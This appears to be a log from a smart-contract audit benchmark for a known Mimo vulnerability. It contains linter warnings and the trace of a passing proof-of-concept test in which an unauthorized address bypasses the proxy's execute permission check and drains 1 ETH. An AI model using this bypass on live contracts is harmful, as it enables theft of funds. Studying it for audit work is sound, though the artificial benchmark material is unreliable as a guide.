@@ -1,0 +1,127 @@
+### ac_code4rena__2022-08-mimo__H4 start 2026-12-03T14:22:20+00:00
+warning[unprotected-initializer]: upgradeable initializer is not protected against direct implementation calls
+    ╭▸ contracts/code4rena/2022-08-mimo/H4_MIMOAutoAction/MIMOProxyFactory.sol:703:12
+    │
+703 │   function initialize() external initializer {
+    │            ━━━━━━━━━━
+    │
+    ╰ help: https://getfoundry.sh/forge/linting/unprotected-initializer
+
+warning[missing-zero-check]: address parameter is used in a state write or value transfer without a zero-address check
+    ╭▸ contracts/code4rena/2022-08-mimo/H4_MIMOAutoAction/MIMOProxyFactory.sol:728:20
+    │
+728 │   function execute(address target, bytes calldata data) public payable override returns (bytes memory response) {
+    │                    ━━━━━━━━━━━━━━
+    │
+    ╰ help: https://getfoundry.sh/forge/linting/missing-zero-check
+
+warning[reentrancy-events]: event emitted after an external call; reentrancy can reorder or fabricate logs that off-chain consumers rely on
+    ╭▸ contracts/code4rena/2022-08-mimo/H4_MIMOAutoAction/MIMOProxyFactory.sol:761:5
+    │
+761 │     emit Execute(target, data, response);
+    │     ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+    │
+    ╰ help: https://getfoundry.sh/forge/linting/reentrancy-events
+
+warning[return-bomb]: external call with a gas limit may copy unbounded return data
+    ╭▸ contracts/code4rena/2022-08-mimo/H4_MIMOAutoAction/MIMOProxyFactory.sol:753:27
+    │
+753 │     (success, response) = target.delegatecall{ gas: stipend }(data);
+    │                           ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+    │
+    ╰ help: https://getfoundry.sh/forge/linting/return-bomb
+
+warning[missing-zero-check]: address parameter is used in a state write or value transfer without a zero-address check
+    ╭▸ contracts/code4rena/2022-08-mimo/H4_MIMOAutoAction/MIMOProxyFactory.sol:791:30
+    │
+791 │   function transferOwnership(address newOwner) external override {
+    │                              ━━━━━━━━━━━━━━━━
+    │
+    ╰ help: https://getfoundry.sh/forge/linting/missing-zero-check
+
+warning[calls-loop]: external call inside a loop
+    ╭▸ contracts/code4rena/2022-08-mimo/H4_MIMOAutoAction/MIMOProxyFactory.sol:807:47
+    │
+807 │       (bool success, bytes memory response) = targets[i].call(data[i]);
+    │                                               ━━━━━━━━━━━━━━━━━━━━━━━━
+    │
+    ╰ help: https://getfoundry.sh/forge/linting/calls-loop
+
+warning[require-revert-in-loop]: `require` or `revert` inside a loop
+    ╭▸ contracts/code4rena/2022-08-mimo/H4_MIMOAutoAction/MIMOProxyFactory.sol:812:13
+    │
+812 │             revert(add(32, response), returndata_size)
+    │             ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+    │
+    ╰ help: https://getfoundry.sh/forge/linting/require-revert-in-loop
+
+warning[require-revert-in-loop]: `require` or `revert` inside a loop
+    ╭▸ contracts/code4rena/2022-08-mimo/H4_MIMOAutoAction/MIMOProxyFactory.sol:815:11
+    │
+815 │           revert CustomErrors.LOW_LEVEL_CALL_FAILED();
+    │           ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+    │
+    ╰ help: https://getfoundry.sh/forge/linting/require-revert-in-loop
+
+warning[missing-zero-check]: address parameter is used in a state write or value transfer without a zero-address check
+    ╭▸ contracts/code4rena/2022-08-mimo/H4_MIMOAutoAction/MIMOProxyFactory.sol:847:15
+    │
+847 │   constructor(address _mimoProxyBase) {
+    │               ━━━━━━━━━━━━━━━━━━━━━━
+    │
+    ╰ help: https://getfoundry.sh/forge/linting/missing-zero-check
+
+warning[reentrancy-events]: event emitted after an external call; reentrancy can reorder or fabricate logs that off-chain consumers rely on
+    ╭▸ contracts/code4rena/2022-08-mimo/H4_MIMOAutoAction/MIMOProxyFactory.sol:877:5
+    │
+877 │     emit DeployProxy(msg.sender, owner, address(proxy));
+    │     ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+    │
+    ╰ help: https://getfoundry.sh/forge/linting/reentrancy-events
+
+### build_exit=0
+No files changed, compilation skipped
+
+Ran 1 test for poc/ac_code4rena__2022-08-mimo__H4/MIMOProxy_poc.t.sol:MIMOProxy_poc
+[PASS] test_execute_bypassPermissionViaTrailingCalldata() (gas: 119529)
+Traces:
+  [119529] MIMOProxy_poc::test_execute_bypassPermissionViaTrailingCalldata()
+    ├─ [2968] MIMOProxy::getPermission(0x000000000000000000000000000000000000bEEF, MockTarget: [0xF62849F9A0B5Bf2913b396098F7c7019b51A820a], 0x00000000) [staticcall]
+    │   └─ ← [Return] false
+    ├─ [0] VM::assertFalse(false) [staticcall]
+    │   └─ ← [Return]
+    ├─ [2968] MIMOProxy::getPermission(0x000000000000000000000000000000000000bEEF, MockTarget: [0xF62849F9A0B5Bf2913b396098F7c7019b51A820a], 0xb8e525b0) [staticcall]
+    │   └─ ← [Return] true
+    ├─ [0] VM::assertTrue(true) [staticcall]
+    │   └─ ← [Return]
+    ├─ [0] VM::assertEq(1000000000000000000 [1e18], 1000000000000000000 [1e18]) [staticcall]
+    │   └─ ← [Return]
+    ├─ [0] VM::assertEq(0, 0) [staticcall]
+    │   └─ ← [Return]
+    ├─ [0] VM::startPrank(0x000000000000000000000000000000000000bEEF)
+    │   └─ ← [Return]
+    ├─ [0] VM::expectRevert(custom error 0xf4844814)
+    │   └─ ← [Return]
+    ├─ [26975] MIMOProxy::execute(MockTarget: [0xF62849F9A0B5Bf2913b396098F7c7019b51A820a], 0x)
+    │   └─ ← [Revert] EXECUTION_NOT_AUTHORIZED(0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496, 0x000000000000000000000000000000000000bEEF, 0xF62849F9A0B5Bf2913b396098F7c7019b51A820a, 0x00000000)
+    ├─ [42061] MIMOProxy::execute(MockTarget: [0xF62849F9A0B5Bf2913b396098F7c7019b51A820a], 0x)
+    │   ├─ [6959] MockTarget::fallback() [delegatecall]
+    │   │   ├─ [0] 0x000000000000000000000000000000000000bEEF::receive{value: 1000000000000000000}()
+    │   │   │   └─ ← [Stop]
+    │   │   └─ ← [Stop]
+    │   ├─ emit Execute(target: MockTarget: [0xF62849F9A0B5Bf2913b396098F7c7019b51A820a], data: 0x, response: 0x)
+    │   └─ ← [Return] 0x
+    ├─ [0] VM::assertTrue(true) [staticcall]
+    │   └─ ← [Return]
+    ├─ [0] VM::stopPrank()
+    │   └─ ← [Return]
+    ├─ [0] VM::assertEq(0, 0) [staticcall]
+    │   └─ ← [Return]
+    ├─ [0] VM::assertEq(1000000000000000000 [1e18], 1000000000000000000 [1e18]) [staticcall]
+    │   └─ ← [Return]
+    └─ ← [Stop]
+
+Suite result: ok. 1 passed; 0 failed; 0 skipped; finished in 1.08ms (286.93µs CPU time)
+
+Ran 1 test suite in 10.94ms (1.08ms CPU time): 1 tests passed, 0 failed, 0 skipped (1 total tests)
+### test_exit=0
